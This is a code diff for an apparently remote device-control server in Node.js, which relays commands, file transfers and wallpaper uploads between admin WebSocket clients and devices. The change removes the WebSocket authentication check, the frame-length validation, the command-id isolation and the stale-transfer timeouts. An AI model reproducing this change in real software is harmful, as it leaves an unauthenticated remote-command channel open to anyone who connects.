       else { const t = transfers.get(tid); if (t) { transfers.delete(tid); json(t.res, 410, { err: 'gone' }); } }
     });
+    req.on('close', () => { if (!res.writableEnded) transfers.delete(tid); });
     return;
   }
 
+  /* wallpaper upload -> file_put then wallpaper_set */
   if (path === '/api/wall' && req.method === 'POST') {
     const d = devices.get(url.searchParams.get('id'));
     if (!d || !d.online || !alive(d.ws)) return json(res, 404, { err: 'offline' });
 
     const tid = nextTid();
     const name = 'wall_in_' + Date.now() + '.jpg';
-    transfers.set(tid, { res, kind: 'wall', at: Date.now(), deviceId: d.id });
-    res.on('close', () => { if (!res.writableEnded) transfers.delete(tid); });
+    transfers.set(tid, { res, kind: 'wall', deviceId: d.id });
 
     d.ws.send(JSON.stringify({
       type: 'cmd', cmd: 'file_put', tid,
       path: url.searchParams.get('dir'), name, size: 0
     }));
 
-    pump(req, d, tid);
+    req.on('data', c => { if (alive(d.ws)) d.ws.send(frame('U', tid, c)); });
     req.on('end', () => {
       if (alive(d.ws)) d.ws.send(JSON.stringify({ type: 'cmd', cmd: 'file_put_end', tid }));
       else { const t = transfers.get(tid); if (t) { transfers.delete(tid); json(t.res, 410, { err: 'gone' }); } }
     });
+    req.on('close', () => { if (!res.writableEnded) transfers.delete(tid); });
     return;
   }
 
@@ -1097,13 +772,11 @@ const server = http.createServer(async (req, res) => {
 
 /* ==================== WEBSOCKET ==================== */
 
-const wss = new WebSocketServer({ server, path: '/ws', maxPayload: 16 * 1024 * 1024,
-  verifyClient: (info, cb) => cb(authed(info.req)) });
+const wss = new WebSocketServer({ server, path: '/ws', maxPayload: 16 * 1024 * 1024 });
 
 wss.on('connection', ws => {
   ws.role = null;
   ws.sub = null;
-  ws.cid = ++connSeq;
   ws.alive = true;
   ws.on('pong', () => { ws.alive = true; });
 
@@ -1165,50 +838,27 @@ function onCmd(ws, m) {
     return;
   }
   ws.sub = m.device;
-  const fid = ws.cid + ':' + m.id;
-  d.ws.send(JSON.stringify({ type: 'cmd', id: fid, cmd: m.cmd, ...(m.args || {}) }));
+  d.ws.send(JSON.stringify({ type: 'cmd', id: m.id, cmd: m.cmd, ...(m.args || {}) }));
 }
 
 function onRes(ws, m) {
   if (ws.role !== 'device') return;
-  if (typeof m.id === 'string' && m.id.indexOf(':') > 0)
-    m.id = m.id.slice(m.id.indexOf(':') + 1);
   const s = JSON.stringify(m);
   for (const a of admins) if (a.sub === ws.deviceId && alive(a)) a.send(s);
 }
 
 function onBinary(ws, data) {
-  if (data.length < 5) return;
-
   if (ws.role === 'device') {
     const type = String.fromCharCode(data[0]);
     const tid = data.readUInt32BE(1);
-
     if (type === 'F') {
       const t = transfers.get(tid);
-      if (!t || t.kind !== 'dl') return;
-      let buf = data.subarray(5);
-      if (t.sent + buf.length <= t.start) { t.sent += buf.length; return; }
-      if (t.sent < t.start) { buf = buf.subarray(t.start - t.sent); t.sent = t.start; }
-      if (t.end >= 0) {
-        const room = t.end - t.sent + 1;
-        if (room <= 0) return;
-        if (buf.length > room) buf = buf.subarray(0, room);
-      }
-      t.sent += buf.length;
-      try { t.res.write(buf); } catch (_) {}
-      if (t.end >= 0 && t.sent > t.end) {
-        transfers.delete(tid);
-        if (alive(t.dev.ws)) t.dev.ws.send(JSON.stringify({ type: 'cmd', cmd: 'file_abort', tid }));
-        try { t.res.end(); } catch (_) {}
-      }
+      if (t && t.kind === 'dl') { try { t.res.write(data.subarray(5)); } catch (_) {} }
       return;
     }
-
     for (const a of admins) if (a.sub === ws.deviceId && alive(a)) a.send(data);
     return;
   }
-
   if (ws.role === 'admin') {
     const d = devices.get(ws.sub);
     if (d && alive(d.ws)) d.ws.send(data);
@@ -1220,43 +870,19 @@ function onFile(m) {
   if (!t) return;
 
   if (m.type === 'file_meta') {
-    if (t.kind === 'txt') return;
-    const size = m.size || 0;
-    let start = t.start;
-    let end = t.end >= 0 ? Math.min(t.end, size - 1) : size - 1;
-    if (size === 0 || start >= size) { start = 0; end = size - 1; }
-    const h = {
-      'Content-Type': mime(t.name),
-      'Content-Disposition': (t.inline ? 'inline' : 'attachment') + '; filename="' + t.name + '"',
-      'Accept-Ranges': 'bytes',
-      'Cache-Control': 'no-store'
-    };
-    if (size > 0) h['Content-Length'] = end - start + 1;
-    if (start > 0 || (t.end >= 0 && t.end < size - 1)) {
-      h['Content-Range'] = 'bytes ' + start + '-' + end + '/' + size;
-      t.start = start; t.end = end;
-      try { t.res.writeHead(206, h); } catch (_) {}
-    } else {
-      t.start = 0; t.end = -1;
-      try { t.res.writeHead(200, h); } catch (_) {}
-    }
+    if (m.size) t.res.setHeader('Content-Length', m.size);
     return;
   }
-
   if (m.type === 'file_err') {
     transfers.delete(m.tid);
-    if (!t.res.headersSent) json(t.res, 404, { err: 'not found' });
-    else try { t.res.end(); } catch (_) {}
+    try { t.res.statusCode = 404; t.res.end(); } catch (_) {}
     return;
   }
-
   if (m.type === 'file_end') {
     transfers.delete(m.tid);
-    if (!t.res.headersSent) try { t.res.writeHead(200, {}); } catch (_) {}
     try { t.res.end(); } catch (_) {}
     return;
   }
-
   if (m.type === 'file_put_done') {
     transfers.delete(m.tid);
     if (t.kind === 'wall' && m.ok && m.path) {
@@ -1275,12 +901,6 @@ setInterval(() => {
   const now = Date.now();
   for (const [id, d] of devices) {
     if (!d.online && now - d.lastSeen > OFFLINE_TTL) devices.delete(id);
-  }
-  for (const [tid, t] of transfers) {
-    if (t.at && now - t.at > 120000) {
-      transfers.delete(tid);
-      try { if (!t.res.writableEnded) t.res.destroy(); } catch (_) {}
-    }
   }
   for (const ws of wss.clients) {
     if (ws.alive === false) { try { ws.terminate(); } catch (_) {} continue; }
